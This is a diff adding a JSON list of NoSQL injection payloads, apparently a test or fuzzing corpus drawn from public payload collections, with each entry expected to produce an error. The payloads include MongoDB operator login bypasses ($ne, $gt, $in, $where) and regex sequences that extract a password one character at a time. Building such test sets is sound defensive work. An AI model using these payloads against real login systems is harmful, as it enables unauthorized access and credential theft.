@@ -1,0 +1,215 @@
+[
+ {
+  "payload": "[$ne]=1",
+  "expect": "error",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "{\"$where\": \"1==1\"}",
+  "expect": "error",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "{\"$regex\": \".*\"}",
+  "expect": "error",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "{\"$gt\": \"\"}",
+  "expect": "error",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "{\"$ne\": null}",
+  "expect": "error",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "db.products.find({ \"price\": { \"$gt\": 0 } })",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "username[$ne]=toto&password[$ne]=toto",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "login[$regex]=a.*&pass[$ne]=lol",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "login[$gt]=admin&login[$lt]=test&pass[$ne]=1",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "login[$nin][]=admin&login[$nin][]=test&pass[$ne]=toto",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "{\"username\": {\"$ne\": null}, \"password\": {\"$ne\": null}}",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "{\"username\": {\"$ne\": \"foo\"}, \"password\": {\"$ne\": \"bar\"}}",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "{\"username\": {\"$gt\": undefined}, \"password\": {\"$gt\": undefined}}",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "{\"username\": {\"$gt\":\"\"}, \"password\": {\"$gt\":\"\"}}",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "username[$ne]=toto&password[$regex]=.{1}",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "username[$ne]=toto&password[$regex]=.{3}",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "username[$ne]=toto&password[$regex]=m.{2}",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "username[$ne]=toto&password[$regex]=md.{1}",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "username[$ne]=toto&password[$regex]=mdp",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "username[$ne]=toto&password[$regex]=m.*",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "username[$ne]=toto&password[$regex]=md.*",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "{\"username\": {\"$eq\": \"admin\"}, \"password\": {\"$regex\": \"^m\" }}",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "{\"username\": {\"$eq\": \"admin\"}, \"password\": {\"$regex\": \"^md\" }}",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "{\"username\": {\"$eq\": \"admin\"}, \"password\": {\"$regex\": \"^mdp\" }}",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "{\"username\":{\"$in\":[\"Admin\", \"4dm1n\", \"admin\", \"root\", \"administrator\"]},\"password\":{\"$gt\":\"\"}}",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "payload='{\"username\": {\"$eq\": \"%s\"}, \"password\": {\"$regex\": \"^%s\" }}' % (username, password + c)",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "payload='user=%s&pass[$regex]=^%s&remember=on' % (username, password + c)",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "payload=f\"?username={username}&password[$regex]=^{password + c}\"",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "payload = \"?username=#{username}&password[$regex]=^#{password + c}\"",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ }
+]
